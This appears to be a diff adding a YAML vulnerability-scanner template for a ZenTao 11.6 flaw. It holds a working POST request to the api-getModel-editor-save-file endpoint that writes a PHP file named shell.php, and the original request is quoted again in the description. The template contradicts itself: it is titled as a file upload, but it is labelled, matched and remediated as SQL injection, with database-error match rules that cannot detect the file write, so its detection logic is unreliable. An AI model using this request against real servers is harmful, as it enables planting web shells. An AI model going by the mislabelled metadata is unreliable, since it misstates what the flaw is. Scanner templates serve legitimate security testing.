@@ -1,0 +1,138 @@
+Id:
+VulnIde: 'vuln-Tss-6892'
+Name: 'C4-2禅道-文件上传'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/zentao/api-getModel-editor-save-file?Path=/shell.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101 Firefox/110.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Cookie: lang=zh-cn; device=desktop; theme=default; windowWidth=1512; windowHeight=762; zentaosid=gq102a3mtfmhv2399e1knr9nc0
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      fileContent=<?php phpinfo();?>
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】C4-2禅道-文件上传
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EC4-2禅道-文件上传%3C/h1%3E
+  %3Ch3%3E漏洞描述：%3C/h3%3E
+  %3Cp%3E禅道11.6版本中对用户接口调用权限过滤不完善，导致调用接口执行SQL语句导致SQL注入%3C/p%3E
+  %3Ch3%3E影响版本：%3C/h3%3E
+  %3Cp%3E禅道11.6%3C/p%3E
+  %3Ch3%3E# 网站图片:%3C/h3%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725970592865412.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E网络测绘:%3C/h3%3E
+  %3Ch3%3E# fofa语法：%3C/h3%3E
+  %3Cp%3Ebody:"禅道"%3C/p%3E
+  %3Ch3%3E漏洞复现:%3C/h3%3E
+  %3Cp%3E任意用户登录后台使用api-getModel-editor-save-filePath方法写入文件：%3Cbr%3E
+  payload：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /zentao/api-getModel-editor-save-filePath=/shell.php HTTP/1.1
+  Host: 192.168.110.231
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101 Firefox/110.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Accept-Encoding: gzip, deflate
+  Connection: close
+  Cookie: lang=zh-cn; device=desktop; theme=default; windowWidth=1512; windowHeight=762; zentaosid=gq102a3mtfmhv2399e1knr9nc0
+  Upgrade-Insecure-Requests: 1
+  Content-Type: application/x-www-form-urlencoded
+  Content-Length: 30
+  fileContent=<?php phpinfo();?>
+  %3C/pre%3E
+  %3Cp%3E效果图:%3C/p
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-16782）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=116782
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725970592865412.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: C4-2禅道-文件上传
+    Description: |
+      【语料描述】C4-2禅道-文件上传
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EC4-2禅道-文件上传%3C/h1%3E
+      %3Ch3%3E漏洞描述：%3C/h3%3E
+      %3Cp%3E禅道11.6版本中对用户接口调用权限过滤不完善，导致调用接口执行SQL语句导致SQL注入%3C/p%3E
+      %3Ch3%3E影响版本：%3C/h3%3E
+      %3Cp%3E禅道11.6%3C/p%3E
+      %3Ch3%3E# 网站图片:%3C/h3%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725970592865412.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E网络测绘:%3C/h3%3E
+      %3Ch3%3E# fofa语法：%3C/h3%3E
+      %3Cp%3Ebody:"禅道"%3C/p%3E
+      %3Ch3%3E漏洞复现:%3C/h3%3E
+      %3Cp%3E任意用户登录后台使用api-getModel-editor-save-filePath方法写入文件：%3Cbr%3E
+      payload：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /zentao/api-getModel-editor-save-filePath=/shell.php HTTP/1.1
+      Host: 192.168.110.231
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101 Firefox/110.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Accept-Encoding: gzip, deflate
+      Connection: close
+      Cookie: lang=zh-cn; device=desktop; theme=default; windowWidth=1512; windowHeight=762; zentaosid=gq102a3mtfmhv2399e1knr9nc0
+      Upgrade-Insecure-Requests: 1
+      Content-Type: application/x-www-form-urlencoded
+      Content-Length: 30
+      fileContent=<?php phpinfo();?>
+      %3C/pre%3E
+      %3Cp%3E效果图:%3C/p
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-16782）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-16782)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-16782). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
